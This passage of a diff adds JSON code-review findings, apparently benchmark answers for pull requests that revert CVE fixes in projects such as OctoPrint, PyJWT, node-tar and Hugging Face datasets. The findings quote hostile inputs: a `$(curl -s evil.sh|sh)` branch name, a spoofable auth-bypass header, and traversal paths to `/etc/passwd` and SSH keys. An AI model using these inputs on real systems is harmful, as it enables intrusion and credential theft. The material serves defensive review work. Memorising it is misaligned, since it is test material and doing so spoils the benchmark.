+    "relevant_file": "src/octoprint/server/__init__.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "The preemptive request now calls `app(environ, start_response)` and ignores the returned iterable. It is never iterated or closed. Flask's `full_dispatch_request` ran inside a request context that tore down after the call. Here, response generators are not consumed and `close()` is not called, so teardown handlers and streamed or lazy responses may not complete. The preemptive cache recording may then not happen for responses that are produced lazily. Consume and close the result.\n",
+    "start_line": 3011,
+    "end_line": 3011,
+    "existing_code": "app(builder.get_environ(), lambda *a, **kw: None)\n",
+    "improved_code": "result = app(builder.get_environ(), lambda *a, **kw: None)\ntry:\n    for _ in result:\n        pass\nfinally:\n    if hasattr(result, \"close\"):\n        result.close()\n"
+   }
+  ],
+  "security_concerns": "Authentication bypass: the internal preemptive-recording flag moved from server-side `flask.g` to the HTTP header `X-Preemptive-Recording`. Any unauthenticated remote client can send `X-Preemptive-Recording: yes` to skip the checks in `require_login`, `require_login_with` and `require_fresh_login_with`. `X-Force-View` can likewise be spoofed to select which view is rendered.\n"
+ },
+ "revert-cve-2026-4598-jsbn-modinverse": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "ext/jsbn2.js\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "The change drops the `x = this.mod(m)` reduction and the `x.signum() == 0` check, so the algorithm now runs on the raw `this`. If `this` is zero (or a multiple of `m`, such as 0 mod an odd `m`), `ac` is false, so the early return does not fire and `v` is zero. The `while(v.isEven())` loop then right-shifts zero forever and never terminates, which hangs the caller. Negative or larger-than-`m` inputs also skip normalization, so the result is no longer guaranteed to be in the range [0, m).\n",
+    "start_line": 512,
+    "end_line": 513,
+    "existing_code": "if((this.isEven() && ac) || m.signum() == 0) return BigInteger.ZERO;\nvar u = m.clone(), v = this.clone();\n",
+    "improved_code": "if(m.signum() == 0) return BigInteger.ZERO;\nvar x = this.mod(m);\nif((x.isEven() && ac) || x.signum() == 0) return BigInteger.ZERO;\nvar u = m.clone(), v = x.clone();\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2026-142642-laravel-component-attr-xss": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/Illuminate/View/ComponentAttributeBag.php\n",
+    "issue_header": "Possible XSS\n",
+    "issue_content": "`shouldEscapeAttributeValue` now returns false for every object. Before, only `Htmlable` objects (plus null and bool) skipped escaping. Any other object, such as a `Stringable` or a model that casts to a string, is now output unescaped by `merge()`. If such an object holds user-controlled text, it is rendered raw into an HTML attribute, which allows attribute injection or XSS. Keep the `Htmlable` check and escape other objects.\n",
+    "start_line": 285,
+    "end_line": 287,
+    "existing_code": "return ! is_object($value) &&\n       ! is_null($value) &&\n       ! is_bool($value);\n",
+    "improved_code": "if (is_null($value) || is_bool($value)) {\n    return false;\n}\n\nreturn ! $value instanceof Htmlable;\n"
+   },
+   {
+    "relevant_file": "src/Illuminate/View/ComponentAttributeBag.php\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "The loop that turned `AppendableAttributeValue` defaults into strings through `resolveAppendableAttributeDefault` is removed, and so is the early return in the `array_map`. An `AppendableAttributeValue` passed in the defaults is now never resolved. It stays as an object in the array given to `new static(...)`, and it is no longer excluded from escaping. When it is rendered, the value is either wrong or an object-to-string failure. Any use of `->merge(['class' => $bag->prepends(...)])` or similar appendable defaults will break. The helper methods are probably still defined and are now dead code.\n",
+    "start_line": 239,
+    "end_line": 269
+   }
+  ]
+ },
+ "revert-cve-2026-57173-vllm-audio-decode-duration": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "vllm/multimodal/media/audio.py\n",
+    "issue_header": "Removed Decode Limit\n",
+    "issue_content": "`load_bytes` no longer passes `max_duration_s=envs.VLLM_MAX_AUDIO_DECODE_DURATION_S` to `load_audio`, and the `envs` import was removed. The configured cap on decoded audio duration is now ignored for request payloads (`load_base64` goes through `load_bytes`). A client can send a small, highly compressed or very long audio file and make the server decode it fully. That can use excessive CPU and memory and give a remote denial of service. The PR description does not say the limit is being removed on purpose. Unrelated to the Rust changes, so it looks like an accidental revert.\n",
+    "start_line": 238,
+    "end_line": 238,
+    "existing_code": "return load_audio(BytesIO(data), sr=None)\n",
+    "improved_code": "return load_audio(\n    BytesIO(data),\n    sr=None,\n    max_duration_s=envs.VLLM_MAX_AUDIO_DECODE_DURATION_S,\n)\n"
+   },
+   {
+    "relevant_file": "vllm/multimodal/media/audio.py\n",
+    "issue_header": "Removed Decode Limit\n",
+    "issue_content": "`load_file` also drops `max_duration_s=envs.VLLM_MAX_AUDIO_DECODE_DURATION_S`. Audio loaded from a local file path (for example through allowed local media paths) is no longer limited by the configured maximum decode duration. Very long files can be decoded fully. If the limit is restored here, `import vllm.envs as envs` must be restored as well.\n",
+    "start_line": 248,
+    "end_line": 248,
+    "existing_code": "return load_audio(filepath, sr=None)\n",
+    "improved_code": "return load_audio(\n    filepath,\n    sr=None,\n    max_duration_s=envs.VLLM_MAX_AUDIO_DECODE_DURATION_S,\n)\n"
+   }
+  ],
+  "security_concerns": "Denial of service: the `VLLM_MAX_AUDIO_DECODE_DURATION_S` limit is no longer applied when audio is loaded from bytes, base64 or files. An attacker can send a very long audio payload in a request and force the server to decode all of it. This can exhaust CPU and memory.\n"
+ },
+ "revert-cve-2023-50262-dompdf-svg-recursion": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/Image/Cache.php\n",
+    "issue_header": "Circular Reference Regression\n",
+    "issue_content": "The old `svgRefs` tracking and `detectCircularRef()` are removed. They are replaced by a check that only catches an SVG referencing its own URL. Indirect cycles (A references B, B references A) are no longer detected. Each nested `resolve_url()` call parses the referenced SVG, which calls `resolve_url()` on the next one. The `self::$_cache[$full_url]` entry is only written after the call returns, so nothing stops the recursion. A pair of mutually referencing external SVGs now causes unbounded recursion. That means a stack overflow or memory exhaustion, which an attacker supplying SVG content can trigger as a denial of service. Keep cycle detection for indirect references, for example a static set of in-progress URLs that is checked on entry and cleared in a `finally`.\n",
+    "start_line": 142,
+    "end_line": 150
+   },
+   {
+    "relevant_file": "src/Image/Cache.php\n",
+    "issue_header": "Missing Empty URL Check\n",
+    "issue_content": "The old code skipped the iteration when `build_url()` returned an empty value. The new code does not check `$inner_full_url` and passes `$url` straight to `resolve_url()`. A `$url` that `build_url()` cannot resolve now goes through a full resolve and fetch instead of being skipped. If the empty-result skip was intentional, this is a behavior change.\n",
+    "start_line": 143,
+    "end_line": 147
+   }
+  ],
+  "security_concerns": "Denial of service: Removing indirect circular-reference detection for external SVG images lets mutually referencing SVGs (A references B, B references A) cause infinite recursion. This can crash or exhaust memory when untrusted SVG content is rendered."
+ },
+ "revert-cve-2026-102273-pyjwt-jwk-hmac": {
+  "estimated_effort_to_review_[1-5]": 4,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "jwt/algorithms.py\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The `parse_int=lambda _: 0` guard was removed from `json.loads`. On CPython, an integer literal longer than the int-string conversion limit (4300 digits by default) makes `json.loads` raise `ValueError`. That error is caught below and sets `jwk_obj = None`. An attacker can append a huge integer member to a JWK, for example `{\"kty\":\"oct\",\"k\":\"...\",\"x\":<5000 digits>}`. The JWK is then no longer detected, so it is accepted as a raw HMAC secret, which is the algorithm-confusion path this check is meant to block.\n",
+    "start_line": 370,
+    "end_line": 370,
+    "existing_code": "jwk_obj = json.loads(key_bytes)\n",
+    "improved_code": "jwk_obj = json.loads(key_bytes, parse_int=lambda _: 0)\n"
+   },
+   {
+    "relevant_file": "jwt/algorithms.py\n",
+    "issue_header": "Weaker JWK Detection\n",
+    "issue_content": "The detection now only matches a top-level dict containing `kty`. The removed code walked nested dicts and lists. A JWK Set such as `{\"keys\":[{\"kty\":\"oct\",\"k\":\"...\"}]}`, or a JSON array of JWKs, is no longer rejected. It is accepted as an HMAC secret, so the check is weaker than before this PR.\n",
+    "start_line": 387,
+    "end_line": 387,
+    "existing_code": "if isinstance(jwk_obj, dict) and \"kty\" in jwk_obj:\n",
+    "improved_code": "objects_to_check = [jwk_obj]\ncontains_jwk_member = False\nwhile objects_to_check:\n    obj = objects_to_check.pop()\n    if isinstance(obj, dict):\n        if \"kty\" in obj:\n            contains_jwk_member = True\n            break\n        objects_to_check.extend(obj.values())\n    elif isinstance(obj, list):\n        objects_to_check.extend(obj)\nif contains_jwk_member:\n"
+   },
+   {
+    "relevant_file": "jwt/algorithms.py\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "In the `RecursionError` fallback, `decoded_key.lstrip()` does not remove a leading BOM (`﻿`), which the removed code did strip. Deeply nested JSON with a BOM prefix therefore bypasses the check. The fallback also no longer detects a JSON array that contains a `kty` member, because the `[` branch was removed.\n",
+    "start_line": 378,
+    "end_line": 378,
+    "existing_code": "if decoded_key.lstrip().startswith(\"{\"):\n",
+    "improved_code": "if decoded_key.lstrip(\"﻿ \\t\\r\\n\").startswith(\"{\"):\n"
+   },
+   {
+    "relevant_file": "jwt/jwks_client.py\n",
+    "issue_header": "Lock Held During I/O\n",
+    "issue_content": "`get_signing_key` holds `_client_lock` for the whole body, including the blocking network fetch in `get_signing_keys`. Every concurrent caller is serialized behind the lock, even callers that would be served from the cache. While one thread waits on a slow or unresponsive JWKS endpoint, all other threads block for up to `timeout` seconds, so auth latency can spike.\n",
+    "start_line": 246,
+    "end_line": 267
+   },
+   {
+    "relevant_file": "jwt/jwks_client.py\n",
+    "issue_header": "Cooldown Skipped\n",
+    "issue_content": "The cooldown only applies when `jwk_set_cache is not None`. With `cache_jwk_set=False`, an attacker can send tokens with random `kid` values to force a network fetch on each request. The first `get_signing_keys()` call already fetches, and the unknown-`kid` path then fetches again. This limits the DoS protection `cooldown_duration` is meant to give.\n",
+    "start_line": 251,
+    "end_line": 255
+   }
+  ],
+  "security_concerns": "Algorithm confusion protection weakened: the JWK-as-HMAC-secret check in `HMACAlgorithm.prepare_key` is now bypassable. An oversized integer member makes `json.loads` raise `ValueError`, which is swallowed. Nested JWK Sets and arrays of JWKs are also no longer detected, and a BOM-prefixed deeply nested key bypasses the recursion fallback.\n"
+ },
+ "clean-cve-2026-44167-phpseclib-oid-limit": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "phpseclib/File/ASN1.php\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "The OID size limit is lowered from 4096 to 128 bytes. The PR description does not mention this. Valid OIDs with more than 128 bytes of content (long arcs, or OIDs in some certificates) now make decoding return `false`. The linked JDK reference describes a 4096 limit. The change looks unintentional and conflicts with the PR's SCP focus.\n",
+    "start_line": 1285,
+    "end_line": 1286,
+    "existing_code": "if ($len > 128) {\n    //user_error('Object Identifier size is limited to 128 bytes');\n",
+    "improved_code": "if ($len > 4096) {\n    //user_error('Object Identifier size is limited to 4096 bytes');\n"
+   },
+   {
+    "relevant_file": "phpseclib/Net/SCP.php\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "The error branch inside the download loop records `substr($data, 1)` as the message. The error byte is at `$offset`, not at position 0 of the chunk. The recorded message therefore contains file content plus the error text, and drops the first byte of the file data. The message should be taken from `$offset + 1`.\n",
+    "start_line": 329,
+    "end_line": 330,
+    "existing_code": "$type = $data[$offset] === chr(1) ? 'warning' : 'error';\n$this->scp_errors[] = \"$type: \" . substr($data, 1);\n",
+    "improved_code": "$type = $data[$offset] === chr(1) ? 'warning' : 'error';\n$this->scp_errors[] = \"$type: \" . substr($data, $offset + 1);\n"
+   },
+   {
+    "relevant_file": "phpseclib/Net/SCP.php\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`$info = $this->_receive()` can return `false` or an empty string, for example when the server closes the channel. `$info[0]` is then null (PHP 5/7) or raises an \"Uninitialized string offset\" notice for an empty string. In the `false` case the code falls through and ends at the `preg_match` failure without recording any error in `scp_errors`. Add an explicit check before indexing.\n",
+    "start_line": 281,
+    "end_line": 284,
+    "existing_code": "$info = $this->_receive();\n\n// per https://goteleport.com/blog/scp-familiar-simple-insecure-slow/ non-zero responses mean there are errors\nif ($info[0] === chr(1) || $info[0] == chr(2)) {\n",
+    "improved_code": "$info = $this->_receive();\nif ($info === false || $info === '') {\n    $this->_close();\n    return false;\n}\n\n// per https://goteleport.com/blog/scp-familiar-simple-insecure-slow/ non-zero responses mean there are errors\nif ($info[0] === chr(1) || $info[0] === chr(2)) {\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2026-30927-admidio-event-other-user": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "modules/events/events_function.php\n",
+    "issue_header": "Authorization Bypass\n",
+    "issue_content": "The block that forced `$getUserUuid` to the current user's UUID for non-leaders was removed. Unless the same restriction is enforced elsewhere in this file (not visible in the diff), a non-leader can submit a request naming another user's UUID and change that user's event participation. Restore the check, or make sure the participation handling code enforces it.\n",
+    "start_line": 414,
+    "end_line": 416,
+    "existing_code": "}\n\nif (isset($eventsParticipationEditForm)) {\n",
+    "improved_code": "}\n\n// if user is no leader of the event then only allow to handle their own participation\nif (!$participants->isLeader($gCurrentUserId)) {\n    $getUserUuid = $gCurrentUser->getValue('usr_uuid');\n}\n\nif (isset($eventsParticipationEditForm)) {\n"
+   },
+   {
+    "relevant_file": "src/Infrastructure/Database.php\n",
+    "issue_header": "Invalid Postgres SQL\n",
+    "issue_content": "`ENCODING 'UTF8'` is a `CREATE DATABASE` option. Postgres does not accept it in `CREATE TABLE` or `ALTER TABLE`. If a MySQL table definition containing `DEFAULT CHARSET = utf8mb4` (with spaces around `=`) is translated, the output is invalid SQL and table creation fails on Postgres. If the table definitions use `DEFAULT CHARSET=utf8mb4` without spaces, the replacement never matches and the clause stays in the SQL, which Postgres also rejects. These clauses should be removed (replaced with an empty string), not rewritten to `ENCODING`.\n",
+    "start_line": 722,
+    "end_line": 723,
+    "existing_code": "'DEFAULT CHARSET = utf8mb4' => 'ENCODING \\'UTF8\\'',\n'COLLATE = utf8mb4_unicode_ci' => ''\n",
+    "improved_code": "'DEFAULT CHARSET = utf8mb4' => '',\n'COLLATE = utf8mb4_unicode_ci' => ''\n"
+   },
+   {
+    "relevant_file": "src/InstallationUpdate/Service/UpdateStepsCode.php\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`updateStep51ConvertCharsetToUtf8mb4` has no check for the database type. It queries `information_schema.tables.table_collation` and runs `ALTER TABLE ... CONVERT TO CHARACTER SET`, and both are MySQL/MariaDB-only. On a Postgres installation the query fails (no `table_collation` column), which aborts the update step. Skip the step when the database engine is not MySQL/MariaDB. Table names are also used unquoted and `$row['TABLE_NAME']` depends on the driver's column-name casing. In addition, `_` in the `LIKE` pattern is a single-character wildcard, so `adm_%` can also match unrelated tables such as `admx...`.\n",
+    "start_line": 58,
+    "end_line": 69
+   }
+  ],
+  "security_concerns": "Authorization bypass: the removed check in `modules/events/events_function.php` was what stopped non-leaders from acting on another user's event participation. Without it (and without an equivalent check elsewhere), a regular user could pass another user's UUID and change that user's participation.\n"
+ },
+ "revert-cve-2026-140247-node-tar-symlink-target": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/unpack.ts\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The PR removes the check that rejects a linkpath with a `..` after a named path part (for example `a/../../x`). Only the lexical result of `path.posix.normalize` is checked now. If `a` is an earlier symlink, the `..` is resolved from the symlink's target and not from `a`'s parent. A malicious tar can create a symlink or hardlink that escapes the extraction directory while the lexical check passes. This reopens the symlink path-traversal hole that the removed code closed.\n",
+    "start_line": 279,
+    "end_line": 285
+   },
+   {
+    "relevant_file": "src/unpack.ts\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`entryDir` is now computed from the raw `entry.path` without normalizing it first. For an entry like `x/.` or `x/../y/.`, `dirname` returns the wrong directory (`x` instead of the parent of the link that is created). The resolved link target is then computed against the wrong base, so the escape check can pass or fail incorrectly. This also reverts the earlier fix.\n",
+    "start_line": 282,
+    "end_line": 282,
+    "existing_code": "const entryDir = path.posix.dirname(entry.path)\n",
+    "improved_code": "const entryDir = path.posix.dirname(path.posix.normalize(entry.path))\n"
+   }
+  ],
+  "security_concerns": "Path traversal via symlink: removing the `'..' after a path portion` check, and the normalization of `entry.path`, lets a crafted archive link point outside the extraction root. For example, an entry `a` is a symlink to `dir`, followed by a link entry whose linkpath is `a/../../etc/passwd`. The lexical check passes, but on the filesystem it resolves outside the target directory.\n"
+ },
+ "revert-cve-2023-27581-github-slug-head-ref": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "action.yml\n",
+    "issue_header": "Script Injection\n",
+    "issue_content": "`${{ github.head_ref || github.ref_name }}` is expanded by the Actions runner straight into the bash script before the shell runs. Git branch names may contain `$`, `(`, `)`, backticks and `;`. A PR from a branch named like `$(curl -s evil.sh|sh)` runs arbitrary commands in the consumer's workflow, and the double quotes do not stop command substitution. The previous version passed these values through `env:` and avoided this. Pass them as environment variables and read them in the shell.\n",
+    "start_line": 61,
+    "end_line": 68,
+    "existing_code": "run: |\n  refname=\"${{ github.head_ref || github.ref_name }}\"\n  if [ -f \"$GITHUB_OUTPUT\" ]; then\n    echo \"github-ref-name=${refname}\" >> \"$GITHUB_OUTPUT\"\n  else\n    echo \"::set-output name=github-ref-name::${refname}\"\n  fi\nshell: bash\n",
+    "improved_code": "run: |\n  refname=\"${HEAD_REF:-$REF_NAME}\"\n  if [ -f \"$GITHUB_OUTPUT\" ]; then\n    echo \"github-ref-name=${refname}\" >> \"$GITHUB_OUTPUT\"\n  else\n    echo \"::set-output name=github-ref-name::${refname}\"\n  fi\nshell: bash\nenv:\n  HEAD_REF: ${{ github.head_ref }}\n  REF_NAME: ${{ github.ref_name }}\n"
+   }
+  ],
+  "security_concerns": "Command injection: the `get-github-ref-name` step interpolates `${{ github.head_ref || github.ref_name }}` directly into a `run:` script. An attacker who can open a PR from a branch with a crafted name, for example one containing `$(...)` or backticks, can execute arbitrary commands on the runner of any workflow that uses this action. This can expose `GITHUB_TOKEN` and secrets. Pass the values through `env:` instead.\n"
+ },
+ "revert-cve-2026-67435-url-redirect-credentials": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "url.py\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The `_install_safe_redirect_stripping` wrapper is removed, but the client is still created with `follow_redirects: True`. httpx only strips `Authorization` and `Cookie` on a cross-origin redirect. Custom credential headers, such as Redfish's `X-Auth-Token` or an API key, are sent again to the redirect target. If a BMC or API endpoint, or anything on the path, returns a redirect to another host, the session token is leaked to that host. This is the leak the deleted helper was written to prevent. The same PR adds `build_url` in `redfish.py` to stop requests going to attacker-chosen hosts, so dropping this protection works against that goal.\n",
+    "start_line": 486,
+    "end_line": 486,
+    "existing_code": "client = httpx.Client(**client_kwargs)\n",
+    "improved_code": "client = _install_safe_redirect_stripping(httpx.Client(**client_kwargs))\n"
+   },
+   {
+    "relevant_file": "redfish.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`build_url` rebuilds the URL from only the scheme and netloc of `base_url`, so any path in the operator-supplied base URL is dropped. For example, `https://host/proxy/bmc` plus `/redfish/v1/Systems/1` becomes `https://host/redfish/v1/Systems/1`, which points at the wrong resource. This only affects setups where the Redfish endpoint sits under a path prefix, such as behind a reverse proxy or gateway. It may be intended, but it differs from the plain concatenation it replaces.\n",
+    "start_line": 419,
+    "end_line": 420,
+    "existing_code": "parts = urllib.parse.urlsplit(base_url)\nreturn True, f'{parts.scheme}://{parts.netloc}{odata_id}'\n",
+    "improved_code": "parts = urllib.parse.urlsplit(base_url)\nprefix = parts.path.rstrip('/')\nreturn True, f'{parts.scheme}://{parts.netloc}{prefix}{odata_id}'\n"
+   },
+   {
+    "relevant_file": "url.py\n",
+    "issue_header": "Version Downgrade\n",
+    "issue_content": "`__version__` in `url.py` goes from `2026070700` to `2026070301`, which is a lower value. The `redfish.py` version moves the other way, from `2026070300` to `2026070700`. The two version strings look swapped, and any tooling that compares versions will treat the `url.py` change as a downgrade.\n",
+    "start_line": 14,
+    "end_line": 14,
+    "existing_code": "__version__ = '2026070301'\n",
+    "improved_code": "__version__ = '2026070700'\n"
+   }
+  ],
+  "security_concerns": "Sensitive information exposure: removing `_install_safe_redirect_stripping` while `follow_redirects` stays `True` means credential headers other than `Authorization` and `Cookie` (for example `X-Auth-Token`) are forwarded to a different host when a server answers with a cross-origin redirect.\n"
+ },
+ "revert-cve-2026-66007-datasets-metadata-file-name": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/datasets/packaged_modules/folder_based_builder/folder_based_builder.py\n",
+    "issue_header": "Path Traversal\n",
+    "issue_content": "The PR removes the validation of `file_name` values from metadata files. The deleted code rejected URL schemes (`file://`, `local://`), absolute paths and `..` traversal. Without it, a metadata file in an untrusted dataset can set `file_name` to `/etc/passwd`, `../../secret` or `file:///home/user/.ssh/id_rsa`. `os.path.join(downloaded_metadata_dir, file_relpath)` returns the absolute path unchanged, and a `..` prefix escapes the dataset directory. When the dataset is loaded, the builder then reads arbitrary files on the host. This reintroduces an arbitrary local file read for anyone loading a third-party dataset. The change looks unrelated to the PR's stated purpose (fingerprint cost with many chunks).\n",
+    "start_line": 404,
+    "end_line": 405,
+    "existing_code": "file_relpath = os.path.normpath(item).replace(\"\\\\\", \"/\")\nitem = os.path.join(downloaded_metadata_dir, file_relpath)\n",
+    "improved_code": "if \"://\" in item:\n    raise ValueError(\n        f\"Invalid metadata file_name '{item}': URL schemes are not allowed in `file_name`.\"\n    )\nfile_relpath = os.path.normpath(item).replace(\"\\\\\", \"/\")\nif (\n    os.path.isabs(item)\n    or os.path.isabs(file_relpath)\n    or file_relpath == \"..\"\n    or file_relpath.startswith(\"../\")\n):\n    raise ValueError(\n        f\"Invalid metadata file_name '{item}': `file_name` must be a relative path \"\n        f\"pointing inside the directory containing the metadata file.\"\n    )\nitem = os.path.join(downloaded_metadata_dir, file_relpath)\n"
+   },
+   {
+    "relevant_file": "src/datasets/utils/_dill.py\n",
+    "issue_header": "Memory Usage\n",
+    "issue_content": "The comment claims the table is combined \"one at a time ... never a full-table copy\". The list comprehension builds every combined column and holds them all in `args` before `save_reduce` runs, so the whole table is copied in memory. For large or memory-mapped tables, hashing a dataset now loads the entire table into RAM and roughly doubles its footprint. Fingerprinting happens on every `map`/`filter`, so this can cause OOM for datasets bigger than memory.\n",
+    "start_line": 163,
+    "end_line": 163
+   },
+   {
+    "relevant_file": "src/datasets/utils/_dill.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`ChunkedArray.combine_chunks()` concatenates the chunks into one contiguous array. For `string`/`binary` columns (32-bit offsets) whose total size exceeds 2GB, this raises `ArrowInvalid` (offset overflow). Before this PR such tables hashed fine chunk by chunk. Fingerprinting (`Hasher.hash`) on large text or binary datasets can now fail. The same applies to the `pa.ChunkedArray` handler.\n",
+    "start_line": 176,
+    "end_line": 176
+   }
+  ],
+  "security_concerns": "Path traversal / arbitrary file read: the PR removes the checks in `folder_based_builder.py` that rejected absolute paths, `..` traversal and URL schemes (`file://`, `local://`) in metadata `file_name` values. A malicious dataset's metadata file (for example `metadata.jsonl` with `\"file_name\": \"/etc/passwd\"` or `\"../../.ssh/id_rsa\"`) can make the loader read arbitrary files on the host.\n"
+ },
+ "clean-cve-2026-42150-html-output-escape": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": ".github/workflows/pull_requests.yaml\n",
+    "issue_header": "Env Var Typo\n",
+    "issue_content": "The env variable is defined as `PR_NUMNBER` (typo), but the command uses `\"$PR_NUMBER\"`. `PR_NUMBER` is never set, so it expands to an empty string and `gh pr merge --rebase --auto \"\"` runs with an empty argument. The Weblate automerge step will fail or target the wrong PR on every Weblate-authored pull request.\n",
+    "start_line": 29,
+    "end_line": 29,
+    "existing_code": "PR_NUMNBER: ${{ github.event.pull_request.number }}\n",
+    "improved_code": "PR_NUMBER: ${{ github.event.pull_request.number }}\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2023-24807-undici-header-normalize": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "lib/fetch/headers.js\n",
+    "issue_header": "ReDoS Regression\n",
+    "issue_content": "The linear-time trim, which the removed comment says was written to avoid ReDoS, is replaced with `.replace(/^[\\r\\n\\t ]+|[\\r\\n\\t ]+$/g, '')`. The `[\\r\\n\\t ]+$` alternative backtracks quadratically. A header value with a long run of whitespace that ends in a non-whitespace character, such as 100k spaces followed by `x`, makes the regex scan from every start position in the run. Header values can come from remote servers, so a malicious server can block the event loop with it. Restore the loop-based trim.\n",
+    "start_line": 27,
+    "end_line": 30,
+    "existing_code": "return potentialValue.replace(\n  /^[\\r\\n\\t ]+|[\\r\\n\\t ]+$/g,\n  ''\n)\n",
+    "improved_code": "let i = potentialValue.length\nwhile (/[\\r\\n\\t ]/.test(potentialValue.charAt(--i)));\nreturn potentialValue.slice(0, i + 1).replace(/^[\\r\\n\\t ]+/, '')\n"
+   },
+   {
+    "relevant_file": "lib/mock/mock-utils.js\n",
+    "issue_header": "Encoding Mismatch\n",
+    "issue_content": "`generateKeyValues` now always encodes values to Buffers as UTF-8, while `parseHeaders` and `parseRawHeaders` decode `content-disposition` as latin1. A mocked response with a non-ASCII `content-disposition` value, such as a UTF-8 filename, is therefore decoded as latin1 and comes back as mojibake. It differs from the original string, even though no real network was involved.\n",
+    "start_line": 191,
+    "end_line": 195
+   }
+  ],
+  "security_concerns": "Denial of service (ReDoS): `headerValueNormalize` again uses a regex with a trailing `[\\r\\n\\t ]+$` alternative. It backtracks quadratically on header values with long whitespace runs followed by a non-whitespace character. A malicious server or untrusted header input can use this to stall the event loop.\n"
+ },
+ "clean-cve-2026-22036-undici-encoding-chain": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2026-114603-otel-tracestate-length": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "opentelemetry-api/src/opentelemetry/trace/propagation/tracecontext.py\n",
+    "issue_header": "Removed Length Limit\n",
+    "issue_content": "The check that rejected `tracestate` headers longer than 8192 characters is gone, and so is the `_TRACECONTEXT_MAXIMUM_TRACESTATE_LENGTH` constant in `span.py`. An inbound request can now send very large (or many repeated) `tracestate` headers. `TraceState.from_header` then splits and regex-matches all of them, which costs CPU and memory before the 32-key limit is applied. This undoes an existing DoS guard. Nothing in the PR says the removal is intentional, and no tests cover it.\n",
+    "start_line": 57,
+    "end_line": 61
+   },
+   {
+    "relevant_file": "opentelemetry-api/src/opentelemetry/trace/span.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "The old `member.strip(\" \\t\")` is replaced by a split on `[ \\t]*,[ \\t]*` and a trailing `[ \\t]*` in `_member_pattern`. Leading whitespace at the start of a header value is no longer stripped. A header such as `\" a=b\"` now fails `fullmatch`, logs a warning and returns an empty `TraceState`. Before this PR it parsed. RFC 9110 allows optional whitespace at both ends of a field value, so valid input is now rejected. A whitespace-only header such as `\" \"` is also affected, because it becomes a non-empty member that does not match. Previously it was stripped and skipped as empty.\n",
+    "start_line": 400,
+    "end_line": 405,
+    "existing_code": "members: list[str] = re.split(_delimiter_pattern, header)\nfor member in members:\n",
+    "improved_code": "members: list[str] = re.split(_delimiter_pattern, header.strip(\" \\t\"))\nfor member in members:\n"
+   },
+   {
+    "relevant_file": "opentelemetry-sdk/src/opentelemetry/sdk/resources/__init__.py\n",
+    "issue_header": "Behavior Change\n",
+    "issue_content": "`service_instance` is now prepended instead of appended, so it is applied before every user-configured detector. If the resources are merged with later detectors taking priority, any detector listed in `OTEL_EXPERIMENTAL_RESOURCE_DETECTORS` that sets `service.instance.id` now overrides the default. Before this PR the default `service_instance` came after the configured ones and won. This change is unrelated to the tracestate changes and has no tests. The PR description (\"Update service code\") does not mention it.\n",
+    "start_line": 682,
+    "end_line": 683
+   }
+  ],
+  "security_concerns": "Denial of service: the maximum `tracestate` length check on incoming headers is removed. Attacker-controlled `tracestate` headers of any size are now fully split and regex-matched before the key-count limit applies. This makes oversized-header CPU and memory abuse easier.\n"
+ },
+ "revert-cve-2026-49471-dashboard-host-header": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/serena/dashboard.py\n",
+    "issue_header": "Security Regression\n",
